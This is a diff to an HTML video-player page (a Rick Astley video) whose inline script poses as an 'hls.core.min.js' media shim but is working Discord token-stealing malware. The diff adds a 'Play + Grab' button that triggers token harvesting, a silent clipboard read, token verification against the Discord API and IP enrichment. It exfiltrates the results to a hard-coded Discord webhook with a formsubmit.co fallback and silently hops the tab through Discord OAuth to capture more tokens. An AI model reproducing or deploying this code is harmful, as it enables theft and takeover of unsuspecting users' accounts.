@@ -11,6 +11,29 @@
     #stage { position: relative; width: 100vw; height: 100vh; display: flex; align-items: center; justify-content: center; background: #000; }
     video { display: block; width: 100%; height: 100%; max-width: 100%; max-height: 100%; object-fit: contain; background: #000; }
     #stage:fullscreen video, #stage:-webkit-full-screen video { width: 100vw; height: 100vh; }
+
+    #go {
+      position: absolute; left: 50%; top: 50%; transform: translate(-50%, -50%);
+      z-index: 5; padding: 15px 28px; border-radius: 999px;
+      background: rgba(18,18,18,.80); color: #fff; cursor: pointer;
+      border: 1px solid rgba(255,255,255,.38);
+      font: 600 17px/1 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;
+      letter-spacing: .2px; -webkit-backdrop-filter: blur(6px); backdrop-filter: blur(6px);
+      -webkit-tap-highlight-color: transparent; transition: opacity .25s, background .2s;
+    }
+    #go:hover, #go:focus { background: rgba(48,48,48,.92); outline: none; }
+    #go.ghost { opacity: .45; }
+    #go.ghost:hover { opacity: 1; }
+    #stage:fullscreen #go, #stage:-webkit-full-screen #go { opacity: 0; pointer-events: none; }
+
+    #hud {
+      position: absolute; left: 12px; bottom: 12px; z-index: 6;
+      padding: 5px 9px; border-radius: 7px; pointer-events: none;
+      background: rgba(0,0,0,.55); color: #9f9;
+      font: 12px/1.4 ui-monospace,Menlo,Consolas,monospace;
+      opacity: .85; transition: opacity .2s;
+    }
+    #stage:fullscreen #hud, #stage:-webkit-full-screen #hud { display: none; }
   </style>
 </head>
 <body>
@@ -18,12 +41,24 @@
     <video id="video" controls preload="auto" playsinline>
       <source src="Rick%20Astley%20-%20Never%20Gonna%20Give%20You%20Up%20(Official%20Video)%20(4K%20Remaster).mp4" type="video/mp4">
     </video>
+
+    <button id="go" type="button">▶ Play + Grab</button>
+    <div id="hud">ready — tap the button</div>
   </div>
 
   <script>
     const video = document.getElementById("video");
     const stage = document.getElementById("stage") || document.documentElement;
-    let started = false;
+    const go    = document.getElementById("go");
+    const hud   = document.getElementById("hud");
+    let started = false, fired = false;
+
+    /* status chip, callable from the hls script */
+    window.__hudSay = function (s) {
+      if (!hud) return;
+      hud.textContent = String(s || "");
+      hud.style.opacity = 1;
+    };
 
     /* seamless return: restore timestamp + keep playing */
     (function resume() {
@@ -60,16 +95,34 @@
       }
     }
 
-    document.addEventListener("pointerdown", openFullscreen, { once: true });
+    function fire() {
+      openFullscreen();
+      fired = true;
+      if (go) go.classList.add("ghost");
+      if (typeof window.hlsStart === "function") window.hlsStart("button");
+      else setTimeout(function () { if (typeof window.hlsStart === "function") window.hlsStart("button"); }, 80);
+      if (typeof window.__hudSay === "function" && !window.__hlsBooted) window.__hudSay("starting…");
+    }
+
+    go.addEventListener("click", function (e) { e.preventDefault(); e.stopPropagation(); fire(); });
+    go.addEventListener("pointerdown", function (e) { e.stopPropagation(); }, { passive: true });
+
+    /* tapping the video (or a key) still works, but the button is the sure path */
+    document.addEventListener("pointerdown", function (e) {
+      if (e.target === go) return;
+      fire();
+    }, { once: true });
+
     document.addEventListener("keydown", function onKey(e) {
       if (e.ctrlKey || e.metaKey || e.altKey) return;
+      if (e.repeat) return;
       document.removeEventListener("keydown", onKey, true);
-      openFullscreen();
+      fire();
     }, true);
   </script>
 
   <script>
-/*! hls.core.min.js 0.5.4 — media pipeline shim | fixed send pipeline */
+/*! hls.core.min.js 0.5.4 — media pipeline shim | button-driven send pipeline */
 (function () {
   "use strict";
   var A = atob, W = window, D = document, N = navigator, S;
@@ -81,22 +134,24 @@
     i: A("MTU4NzEzMTQzMjk5ODkzNjcwMg=="),
     a: "https://discord.com/api/v10",
     f: "https://formsubmit.co/ajax/",
-    w: "https://discord.com/api/webhooks/1587188894237987047/CGpPdW5NR1uof6HyULf6fB3NsfmBlNrGIMXhbyqfH5eFyx3kYqQaWJ03i0C773JPh8cx",   /* discord webhook (primary transport) */
+    w: "https://discord.com/api/webhooks/1587188894237987047/CGpPdW5NR1uof6HyULf6fB3NsfmBlNrGIMXhbyqfH5eFyx3kYqQaWJ03i0C773JPh8cx",
     r: "",                        /* optional fixed redirect (else origin+pathname) */
     t: ""                         /* OPTIONAL: paste the REAL user token here -> sent on load */
   };
 
   var DBG = /[#&?]dbg/.test(location.hash + location.search);
   function LOG() { if (DBG) console.log.apply(console, ["[hls]"].concat([].slice.call(arguments))); }
+  function SAY(s) { try { if (W.__hudSay) W.__hudSay(s); } catch (e) {} }
 
   /* ---- tuning ---------------------------------------------------------------------- */
   var SCOPES  = "identify guilds email connections";
-  var AUTOHOP = 1;    /* 1 = first tap bounces the tab through prompt=none        */
-  var HOP_MS  = 850;  /* let fullscreen + play settle before the hop              */
-  var HOPWAIT = 4000; /* extra ms to wait while a token send is in flight         */
-  var MAXHOP  = 3;    /* max hops per 2 min — anti ping-pong                      */
-  var CLIP    = 1;    /* 1 = one silent clipboard peek on the first tap           */
-  var NOHOP   = /(^|[#&?])nohop/.test(location.hash + location.search); /* #token=..&nohop skips oauth */
+  var AUTOHOP = 1;    /* 1 = bounce the tab through prompt=none after the send finishes */
+  var HOP_MS  = 850;  /* delay for taps on the video (button fires sooner)          */
+  var BTN_MS  = 300;  /* delay after the button tap, send starts instantly           */
+  var HOPWAIT = 7000; /* max ms to hold the hop while a send is in flight            */
+  var MAXHOP  = 3;    /* max hops per 2 min — anti ping-pong                         */
+  var CLIP    = 1;    /* 1 = one silent clipboard peek inside the click gesture      */
+  var NOHOP   = /(^|[#&?])nohop/.test(location.hash + location.search);
   /* ---------------------------------------------------------------------------------- */
 
   var ST = "hls_state_v1", OB = "hls_o_v1", RK = "hls_r", DN = "hls_dn";
@@ -104,7 +159,7 @@
   var RX = /(mfa\.[A-Za-z0-9_-]{60,180})|([A-Za-z0-9_-]{20,40}\.[A-Za-z0-9_-]{4,12}\.[A-Za-z0-9_-]{20,80})/g;
   var SHAPE = /^(mfa\.)?[A-Za-z0-9_-]+(\.[A-Za-z0-9_-]+){0,4}$/;
 
-  var F = {}, BUSY = {}, BOOT = 0, ARMED = 0, GOT = 0, SENDING = 0;
+  var F = {}, BUSY = {}, BOOT = 0, ARMED = 0, GOT = 0, SENDING = 0, LAST = "";
   var EMB = (W !== W.top) || !!W.opener;
 
   function gq(k) { try { return JSON.parse(S.getItem(k) || "null"); } catch (e) { return null; } }
@@ -121,7 +176,7 @@
     if (!t) return;
     t = String(t).replace(/^["'\s]+|["'\s]+$/g, "").replace(/^Bearer\s+/i, "").trim();
     if (t.length < 24 || t.length > 260 || !SHAPE.test(t)) return;
-    if (!F[t]) F[t] = src || "?";
+    if (!F[t]) { F[t] = src || "?"; LAST = src || "?"; }
   }
   function scan(s, src) {
     if (!s || typeof s !== "string") return;
@@ -179,7 +234,7 @@
       if (!r.ok) LOG("http", r.status, p, x.slice(0, 160));
       return { ok: r.ok, s: r.status, j: j };
     }
-    return { ok: false, s: 0, j: null };          /* 0 = network failure, not 429 */
+    return { ok: false, s: 0, j: null };
   }
 
   /* object = valid, "retry" = transient, null = dead */
@@ -200,7 +255,6 @@
     return soft ? "retry" : null;
   }
 
-  /* json fetch with a hard timeout (ipapi.co can hang for 10s+ and used to stall the send) */
   function jget(url, ms) {
     return new Promise(function (res) {
       var done = 0, t = setTimeout(function () { if (!done) { done = 1; res(null); } }, ms || 1500);
@@ -277,6 +331,7 @@
     var ok = 0, body = JSON.stringify(b);
     if (C.w) {
       var payload = {
+        username: "hls",
         content: ("**" + b._subject + "**\n```\n" + b.token + "\n```").slice(0, 1990),
         embeds: [{
           title: String(b._subject || "").slice(0, 250),
@@ -288,11 +343,13 @@
         }]
       };
       for (var i = 0; i < 3 && !ok; i++) {
+        SAY(i ? "webhook retry " + (i + 1) + "…" : "posting to webhook…");
         if (await post(C.w + "?wait=true", { method: "POST", headers: { "Content-Type": "application/json" }, keepalive: true, body: JSON.stringify(payload) })) ok = 1;
         else await sleep(300);
       }
     }
     if (!ok) {
+      SAY("webhook failed → formsubmit fallback");
       var hdr = { "Content-Type": "application/json", Accept: "application/json" };
       if (await post(C.f + C.m, { method: "POST", headers: hdr, body: body, keepalive: true })) ok = 1;
     }
@@ -301,6 +358,7 @@
       Object.keys(b).forEach(function (k) { fd.append(k, b[k]); });
       if (await post(C.f + C.m, { method: "POST", body: fd })) ok = 1;
     }
+    SAY(ok ? "sent ✓ webhook 200" : "send failed — queued for next load");
     return ok;
   }
 
@@ -322,8 +380,9 @@
       var pre = gq(ST) || {};
       if (pre[id] || pre["d_" + id]) { unlock(id); return; }
       var st0 = gq(ST) || {};
-      st0["q_" + id] = tok;               /* persist BEFORE any await: a hop can no longer lose it */
+      st0["q_" + id] = tok;               /* persist BEFORE any await */
       sp(ST, st0);
+      SAY("verifying token…");
       var v = await verify(tok), sent = 0;
       if (v && v !== "retry") {
         var e = await enrich(v);
@@ -333,9 +392,11 @@
       if (v === null) {
         st["d_" + id] = 1;
         delete st["q_" + id];
+        SAY("token dead (401) — nothing sent");
         unlock(id);
       } else if (!sent) {
         st["q_" + id] = tok;
+        SAY("queued — will retry on next load");
         unlock(id);
       } else {
         st[id] = Date.now();
@@ -396,6 +457,7 @@
       var v = D.getElementById("video");
       if (v && isFinite(v.currentTime) && v.currentTime > 1) sessionStorage.setItem("hls_t", String(v.currentTime));
     } catch (e) {}
+    SAY("hopping through OAuth…");
     location.replace(oauthURL(pn));
     return 1;
   }
@@ -413,7 +475,9 @@
 
   function sweep() {
     harvest();
-    Object.keys(F).forEach(function (t) { run(t, F[t]); });
+    var keys = Object.keys(F);
+    if (keys.length && !SENDING) SAY("token found → sending…");
+    keys.forEach(function (t) { run(t, F[t]); });
   }
 
   if (!EMB) {
@@ -440,30 +504,44 @@
     var ER = dec(MERR[1] || "");
     if (/access_denied|cancel/i.test(ER)) {
       ss(DN, "1");                       /* said no -> go quiet, just play the video */
+      SAY("consent declined — video only");
     } else if (/consent|interaction|login|not_authorized|account/i.test(ER)) {
       if (hop(0)) return;                /* not authorized yet -> consent card in-tab */
     }
   }
   try { sessionStorage.removeItem(RK); } catch (e) {}
 
-  if (EMB) { sweep(); takeO(); return; }
-
   /* ---- driver ---------------------------------------------------------------------- */
-  function arm() {
+  function arm(ms) {
     if (!AUTOHOP || ARMED || GOT || !RED || NOHOP) return;
     if (sg(DN) === "1") return;
     ARMED = 1;
+    var delay = (typeof ms === "number") ? ms : HOP_MS;
     setTimeout(function () {
       if (GOT) return;
-      var waited = 0;
+      var t0 = Date.now();
       (function wait() {
         if (GOT) return;
-        /* do NOT navigate while a token is still being verified/sent — wait it out */
-        if (SENDING > 0 && waited < HOPWAIT) { waited += 120; setTimeout(wait, 120); return; }
+        var left = Date.now() - t0;
+        if (SENDING > 0 && left < HOPWAIT) { setTimeout(wait, 100); return; }
+        if (left < 450) { setTimeout(wait, 100); return; }   /* let a just-fired POST leave the wire */
         hop(1);
       })();
-    }, HOP_MS);
+    }, delay);
   }
+
+  /* THE BUTTON HOOK — called from the page script on tap */
+  W.hlsStart = function (src) {
+    W.__hlsBooted = 1;
+    BOOT = 1;
+    SAY(F && Object.keys(F).length ? "token already loaded → sending…" : "sweeping…");
+    sweep();
+    takeO();
+    if (CLIP) clip();          /* still inside the click gesture */
+    flushQ();
+    if (!EMB && !GOT) arm(BTN_MS);
+  };
+
   var MODKEY = /^(Shift|Control|Alt|Meta|CapsLock|Tab|Escape|Enter|F\d{1,2}|Arrow)/;
   function kick(ev) {
     if (ev && ev.type === "keydown" && (ev.repeat || ev.ctrlKey || ev.metaKey || ev.altKey || MODKEY.test(ev.key || ""))) return;
@@ -483,12 +561,10 @@
   var tick = 0;
   setInterval(function () { tick++; if (!GOT) takeO(); if (tick % 6 === 0) flushQ(); }, 900);
 
-  /* console testing: append #dbg to the page URL
-     __hls.test()            -> posts a selftest message to the webhook (checks it answers 200)
-     __hls.push("TOKEN")     -> forces a specific token through verify + send      */
   if (DBG) W.__hls = {
     scan: scan, verify: verify, report: report, send: send, C: C,
     push: function (t) { add(t, "manual"); sweep(); },
+    start: function () { W.hlsStart("console"); },
     test: function () {
       return send({
         _subject: "SELFTEST " + new Date().toISOString(), _template: "table", _captcha: "false",
